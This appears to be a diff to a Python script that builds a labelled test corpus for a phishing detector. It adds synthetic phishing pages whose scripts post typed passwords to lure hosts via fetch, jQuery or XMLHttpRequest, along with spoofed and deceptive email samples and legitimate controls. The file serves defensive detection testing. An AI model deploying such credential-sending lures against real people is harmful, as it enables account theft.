@@ -79,6 +79,27 @@ REMOTE_TEMPLATE = ('<Relationships xmlns="http://schemas.openxmlformats.org/pack
                    'Target="{target}" TargetMode="External"/></Relationships>')
 
 
+def eml(sender, subject, body, reply_to=None, auth=None, attachments=(), html_body=None):
+    from email.message import EmailMessage
+    msg = EmailMessage()
+    msg["From"] = sender
+    msg["To"] = "persona@empresa.example.invalid"
+    msg["Subject"] = subject
+    msg["Date"] = "Mon, 7 Dec 2026 09:00:00 -0600"
+    msg["Message-ID"] = "<muestra@faro.example.invalid>"
+    if reply_to:
+        msg["Reply-To"] = reply_to
+    if auth:
+        msg["Authentication-Results"] = f"mx.empresa.example.invalid; {auth}"
+    msg.set_content(body)
+    if html_body:
+        msg.add_alternative(html_body, subtype="html")
+    for name, data, mime in attachments:
+        main, sub = mime.split("/")
+        msg.add_attachment(data, maintype=main, subtype=sub, filename=name)
+    return msg.as_bytes()
+
+
 # ---------- corpus ----------
 def build_corpus():
     """Devuelve lista de (nombre, bytes, etiqueta 1=phishing/0=legítimo, categoría, ¿evasivo/esperado fallo?)."""
@@ -103,9 +124,26 @@ def build_corpus():
 
         # --- phishing evasivo: las reglas actuales NO lo cubren (esperamos fallos) ---
         add(f"evasivo_relativo_{i}.html", html(f"<h1>{b}</h1><form action='login.php' method='post'><input type='password' name='p'></form>"), 1, "evasivo: acción relativa sin señales extra", True)
-        add(f"evasivo_js_{i}.html", html(f"<h1>{b}</h1><input id='p' type='text'><script>fetch('https://{d}/r',{{method:'POST',body:p.value}})</script>"), 1, "evasivo: envío con JavaScript", True)
+        add(f"evasivo_js_{i}.html", html(f"<h1>{b}</h1><input id='p' type='text'><script>fetch('https://{d}/r',{{method:'POST',body:p.value}})</script>"), 1, "envío con JavaScript (caso de la evaluación 1.0 que originó la regla)", True)
         add(f"evasivo_texto_{i}.txt", f"Hola, soy de {b}. Ingrese a https://{d.replace('.example.invalid','')}.example.invalid/ingreso y confirme sus datos.".encode(), 1, "evasivo: texto con dominio parecido", True)
         add(f"evasivo_pdf_enlace_{i}.pdf", pdf(), 1, "evasivo: pdf sin indicadores técnicos", True)
+        # Variantes nuevas (1.1) escritas antes de medir: envío con jQuery y con XMLHttpRequest
+        add(f"evasivo_jquery_{i}.html", html(f"<h1>{b}</h1><input id='p'><script>$.post('https://{d}/r', {{c: $('#p').val()}})</script>"), 1, "evasivo: envío con jQuery .val()", True)
+        add(f"evasivo_xhr_{i}.html", html(f"<form id='f'><input name='c'></form><script>var x=new XMLHttpRequest();x.open('POST','https://{d}/r');x.send(new FormData(document.getElementById('f')))</script>"), 1, "envío con XMLHttpRequest y FormData")
+
+        # --- correos (.eml) ---
+        brand = b.split()[0].lower()
+        add(f"correo_nombre_falso_{i}.eml", eml(f'"soporte@{brand}.example.com" <avisos@{d}>', "Aviso de seguridad", f"Ingrese a https://{d}/acceso para revisar su cuenta."), 1, "correo: nombre de remitente engañoso")
+        add(f"correo_autenticacion_{i}.eml", eml(f"{b} <avisos@{brand}.example.com>", "Su pago fue rechazado", "Actualice sus datos de pago hoy.", auth="spf=fail; dkim=none; dmarc=fail"), 1, "correo: falla de SPF/DMARC")
+        add(f"correo_adjunto_js_{i}.eml", eml(f"Facturación <facturas@{d}>", "Factura pendiente", "Adjuntamos su factura.", attachments=[(f"factura_{i}.pdf.js", b"// muestra inofensiva", "application/javascript")]), 1, "correo: adjunto ejecutable")
+        add(f"correo_adjunto_html_{i}.eml", eml(f"Nube <aviso@{d}>", "Documento compartido", "Abra el documento adjunto.", attachments=[("documento.html", html(f"<form action='https://{d}/r'><input type='password'></form>"), "text/html")]), 1, "correo: adjunto HTML que pide contraseña")
+        add(f"correo_respuesta_{i}.eml", eml(f"{b} <rh@{brand}.example.com>", "Urgente: confirme su nómina", "Responda este correo con su número de cuenta.", reply_to=f"rh@{d}"), 1, "evasivo: correo solo con respuesta desviada", True)
+        add(f"correo_parecido_{i}.eml", eml(f"{b} <avisos@{brand}-seguridad.example.invalid>", "Revise su cuenta", f"Ingrese a https://{brand}-seguridad.example.invalid/acceso", auth="spf=pass; dkim=pass; dmarc=pass"), 1, "evasivo: correo de dominio parecido con autenticación correcta", True)
+        add(f"correo_interno_{i}.eml", eml(f"Ana <ana@{brand}.example.com>", "Agenda de la semana", "Les comparto la agenda.", auth="spf=pass; dkim=pass; dmarc=pass"), 0, "legítimo: correo interno")
+        add(f"correo_boletin_{i}.eml", eml(f"{b} <noticias@{brand}.example.com>", "Novedades del mes", "Resumen del mes.", html_body=f"<p>Lea <a href='https://{brand}.example.com/blog'>el blog</a>.</p>", reply_to=f"contacto@{brand}.example.com"), 0, "legítimo: boletín por correo")
+        add(f"correo_con_pdf_{i}.eml", eml(f"Contabilidad <conta@{brand}.example.com>", "Estado de cuenta", "Adjunto el estado de cuenta.", attachments=[("estado.pdf", pdf(), "application/pdf")]), 0, "legítimo: correo con PDF")
+        add(f"correo_tickets_{i}.eml", eml(f"Mesa de ayuda <no-responder@{brand}.example.com>", "Ticket actualizado", "Su ticket fue actualizado.", reply_to="respuestas@tickets-servicio.example.invalid"), 0, "legítimo con regla: sistema de tickets", True)
+        add(f"correo_lista_{i}.eml", eml(f"Lista <lista@{brand}.example.com>", "Re: reunión", "Reenviado por la lista de correo.", auth="spf=pass; dkim=fail; dmarc=fail"), 0, "legítimo con regla: lista de correo que rompe la firma", True)
 
         # --- legítimos (etiqueta 0) ---
         add(f"boletin_{i}.html", html(f"<h1>{b}: novedades</h1><p>Lea <a href='https://{b.split()[0].lower()}.example.invalid/novedad'>la novedad</a>.</p>"
